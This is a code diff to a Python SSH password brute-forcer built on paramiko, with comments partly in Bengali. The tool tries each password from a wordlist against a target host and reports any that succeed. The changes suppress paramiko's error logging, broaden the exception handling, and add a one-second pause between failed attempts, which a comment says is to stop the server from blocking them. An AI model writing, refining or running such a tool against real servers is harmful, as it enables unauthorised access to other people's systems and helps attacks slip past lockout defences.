@@ -3,6 +3,10 @@ import paramiko
 import argparse
 import sys
 import time
+import logging
+
+# Paramiko-র অপ্রয়োজনীয় এরর লুকানোর জন্য
+logging.getLogger('paramiko').setLevel(logging.CRITICAL)
 
 def try_ssh_login(ip, username, password):
     """Attempts to login via SSH with the given credentials."""
@@ -10,12 +14,13 @@ def try_ssh_login(ip, username, password):
     ssh.set_missing_host_key_policy(paramiko.AutoAddPolicy())
     
     try:
-        # 3 second timeout for the connection attempt
         ssh.connect(ip, port=22, username=username, password=password, timeout=3)
         return True
     except paramiko.AuthenticationException:
         return False
-    except Exception as e:
+    except paramiko.SSHException:
+        return False
+    except Exception:
         return False
     finally:
         ssh.close()
@@ -47,7 +52,9 @@ def main():
         if try_ssh_login(args.target, args.user, password):
             print(f"\n[+] SUCCESS! Password found for '{args.user}': {password}")
             sys.exit(0)
-            time.sleep(1)
+        
+        # SSH সার্ভারকে ব্লক করতে না দেওয়ার জন্য ১ সেকেন্ড বিরতি
+        time.sleep(1)
             
     print("\n[-] No valid password found in the wordlist.")
 
